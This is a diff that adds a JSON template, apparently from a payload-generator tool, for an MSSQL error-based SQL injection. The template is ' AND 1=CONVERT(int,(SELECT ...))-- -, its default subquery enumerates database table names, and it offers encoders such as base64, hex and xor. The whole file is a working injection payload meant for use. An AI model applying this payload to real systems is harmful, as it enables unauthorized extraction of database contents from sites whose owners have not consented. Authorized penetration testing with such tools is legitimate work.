@@ -1,0 +1,31 @@
+{
+  "id": "sqli.mssql.error",
+  "category": "sqli",
+  "name": "MSSQL error-based injection (CONVERT)",
+  "description": "CONVERT(int,...) leaks data via conversion error. MSSQL.",
+  "fields": [
+    {
+      "name": "query",
+      "type": "textarea",
+      "label": "Subquery",
+      "default": "TOP 1 TABLE_NAME FROM INFORMATION_SCHEMA.TABLES",
+      "description": "Injected subquery/expression"
+    }
+  ],
+  "template": "' AND 1=CONVERT(int,(SELECT {{query}}))-- -",
+  "outputFormats": [
+    "raw",
+    "url",
+    "base64"
+  ],
+  "encoders": [
+    "none",
+    "base64",
+    "hex",
+    "url",
+    "xor"
+  ],
+  "escapeContext": "none",
+  "lineEnding": "LF",
+  "trailingNewline": false
+}
